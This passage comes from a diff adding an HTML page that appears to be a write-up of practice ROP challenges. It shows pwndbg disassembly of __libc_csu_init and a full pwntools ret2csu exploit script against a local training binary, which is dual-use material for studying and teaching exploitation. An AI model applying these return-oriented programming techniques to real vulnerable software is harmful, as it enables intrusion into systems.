+<span class="n">io</span><span class="p">.</span><span class="nf">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt; </span><span class="sh">'</span><span class="p">)</span>
+<span class="n">io</span><span class="p">.</span><span class="nf">sendline</span><span class="p">(</span><span class="n">pivot_payload</span><span class="p">)</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+<h2 id="ret2csu">ret2csu</h2>
+
+<p>this time most of the useful gadgets are gone completely
+but in every binary there is a function called __libc_csu_init which is a setup function
+which allows us to control most of the registers:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pwndbg&gt; x/10i 0x40069a
+   0x40069a &lt;__libc_csu_init+90&gt;:       pop    rbx
+   0x40069b &lt;__libc_csu_init+91&gt;:       pop    rbp
+   0x40069c &lt;__libc_csu_init+92&gt;:       pop    r12
+   0x40069e &lt;__libc_csu_init+94&gt;:       pop    r13
+   0x4006a0 &lt;__libc_csu_init+96&gt;:       pop    r14
+   0x4006a2 &lt;__libc_csu_init+98&gt;:       pop    r15
+   0x4006a4 &lt;__libc_csu_init+100&gt;:      ret
+   0x4006a5:    nop
+</code></pre></div></div>
+
+<p>we first start from __libc_csu_init+90 to pop values into these registers
+and then use the same function but earlier (__libc_csu_init+64) to move the values we popped
+into the argument registers:</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pwndbg&gt; x/20i 0x400680
+   0x400680 &lt;__libc_csu_init+64&gt;:       mov    rdx,r15
+   0x400683 &lt;__libc_csu_init+67&gt;:       mov    rsi,r14
+   0x400686 &lt;__libc_csu_init+70&gt;:       mov    edi,r13d
+   0x400689 &lt;__libc_csu_init+73&gt;:       call   QWORD PTR [r12+rbx*8]
+   0x40068d &lt;__libc_csu_init+77&gt;:       add    rbx,0x1
+   0x400691 &lt;__libc_csu_init+81&gt;:       cmp    rbp,rbx
+   0x400694 &lt;__libc_csu_init+84&gt;:       jne    0x400680 &lt;__libc_csu_init+64&gt;
+   0x400696 &lt;__libc_csu_init+86&gt;:       add    rsp,0x8
+   0x40069a &lt;__libc_csu_init+90&gt;:       pop    rbx
+   0x40069b &lt;__libc_csu_init+91&gt;:       pop    rbp
+   0x40069c &lt;__libc_csu_init+92&gt;:       pop    r12
+   0x40069e &lt;__libc_csu_init+94&gt;:       pop    r13
+   0x4006a0 &lt;__libc_csu_init+96&gt;:       pop    r14
+   0x4006a2 &lt;__libc_csu_init+98&gt;:       pop    r15
+   0x4006a4 &lt;__libc_csu_init+100&gt;:      ret
+</code></pre></div></div>
+
+<p>and then we continue with the win condition which is to call <code class="language-plaintext highlighter-rouge">ret2win(0xdeadbeefdeadbeef, 0xcafebabecafebabe, 0xd00df00dd00df00d)</code>:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="p">.</span><span class="nf">update</span><span class="p">(</span><span class="n">arch</span><span class="o">=</span><span class="sh">'</span><span class="s">amd64</span><span class="sh">'</span><span class="p">,</span> <span class="n">log_level</span><span class="o">=</span><span class="sh">'</span><span class="s">debug</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./ret2csu</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">rop</span> <span class="o">=</span> <span class="nc">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
+<span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="n">path</span><span class="p">)</span>
+
+<span class="n">csugadget1</span> <span class="o">=</span> <span class="mh">0x40069a</span> 
+<span class="n">csugadget2</span> <span class="o">=</span> <span class="mh">0x400680</span> 
+
+<span class="n">pop_rdi</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">pop rdi</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">ret</span> <span class="o">=</span> <span class="n">rop</span><span class="p">.</span><span class="nf">find_gadget</span><span class="p">([</span><span class="sh">'</span><span class="s">ret</span><span class="sh">'</span><span class="p">])[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">win</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">symbols</span><span class="p">[</span><span class="sh">'</span><span class="s">ret2win</span><span class="sh">'</span><span class="p">]</span> 
+<span class="n">_init</span> <span class="o">=</span> <span class="nf">next</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="nf">search</span><span class="p">(</span><span class="nf">p64</span><span class="p">(</span><span class="n">elf</span><span class="p">.</span><span class="n">symbols</span><span class="p">[</span><span class="sh">'</span><span class="s">_init</span><span class="sh">'</span><span class="p">])))</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="nf">flat</span><span class="p">([</span>
+    <span class="sa">b</span><span class="sh">'</span><span class="s">A</span><span class="sh">'</span> <span class="o">*</span> <span class="mi">32</span><span class="p">,</span>          <span class="c1"># offset = 32
+</span>    <span class="sa">b</span><span class="sh">'</span><span class="s">FAKE_RBP</span><span class="sh">'</span><span class="p">,</span>        <span class="c1"># fake rbp
+</span>    <span class="n">csugadget1</span><span class="p">,</span>         <span class="c1"># __libc_csu_init+90
+</span>    <span class="mi">0</span><span class="p">,</span>                  <span class="c1"># pop rbx
+</span>    <span class="mi">1</span><span class="p">,</span>                  <span class="c1"># pop rbp 
+</span>    <span class="n">_init</span><span class="p">,</span>              <span class="c1"># pop r12
+</span>    <span class="mi">0</span><span class="p">,</span>                  <span class="c1"># pop r13 
+</span>    <span class="mh">0xcafebabecafebabe</span><span class="p">,</span> <span class="c1"># pop r14 (mov rsi, r14 -&gt; 0xcafebabecafebabe)  
+</span>    <span class="mh">0xd00df00dd00df00d</span><span class="p">,</span> <span class="c1"># pop r15 (mov rdx, r15 -&gt; 0xd00df00dd00df00d)
+</span>    <span class="n">csugadget2</span><span class="p">,</span>         <span class="c1"># __libc_csu_init+64
+</span>    <span class="mi">0</span><span class="p">,</span>                  <span class="c1"># add rsp, 8 
+</span>    <span class="mi">0</span><span class="p">,</span>                  <span class="c1"># pop rbx
+</span>    <span class="mi">0</span><span class="p">,</span>                  <span class="c1"># pop rbp  
+</span>    <span class="mi">0</span><span class="p">,</span>                  <span class="c1"># pop r12  
+</span>    <span class="mi">0</span><span class="p">,</span>                  <span class="c1"># pop r13  
+</span>    <span class="mi">0</span><span class="p">,</span>                  <span class="c1"># pop r14  
+</span>    <span class="mi">0</span><span class="p">,</span>                  <span class="c1"># pop r15  
+</span>    <span class="n">pop_rdi</span><span class="p">,</span>            <span class="c1"># pop rdi
+</span>    <span class="mh">0xdeadbeefdeadbeef</span><span class="p">,</span> <span class="c1"># rdi -&gt; 0xdeadbeefdeadbeef
+</span>    <span class="n">win</span>                 <span class="c1"># ret2win(0xdeadbeefdeadbeef, 0xcafebabecafebabe, 0xd00df00dd00df00d)
+</span><span class="p">])</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt;</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">io</span><span class="p">.</span><span class="nf">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+                    </article>
+
+                    <footer class="page-footer">
+                        <div class="phrack-bar">-----------------------------------------------------------------------------</div>
+                        <div class="page-footer-row">
+                            <span>EOF</span>
+                            <a href="#top" class="page-footer-link" id="back-to-top">[ top ]</a>
+                        </div>
+                    </footer>
+                </div>
+            </main>
+        </div>
+    </div>
+    </div>
+
+    <script>
+        (function () {
+            var shell = document.getElementById('site-shell');
+            var btn = document.getElementById('sidebar-toggle');
+            if (shell && btn) {
+                btn.addEventListener('click', function () {
+                    var collapsed = shell.classList.toggle('sidebar-collapsed');
+                    btn.setAttribute('aria-expanded', String(!collapsed));
+                });
+            }
+
+            var select = document.getElementById('theme-select');
+            if (select) {
+                select.value = document.documentElement.getAttribute('data-theme') || 'night';
+                select.addEventListener('change', function () {
+                    document.documentElement.setAttribute('data-theme', select.value);
+                    localStorage.setItem('theme', select.value);
+                });
+            }
+
+            var topLink = document.getElementById('back-to-top');
+            if (topLink) {
+                topLink.addEventListener('click', function (e) {
+                    e.preventDefault();
+                    window.scrollTo(0, 0);
+                });
+            }
+
+        })();
+    </script>
+</body>
+</html>
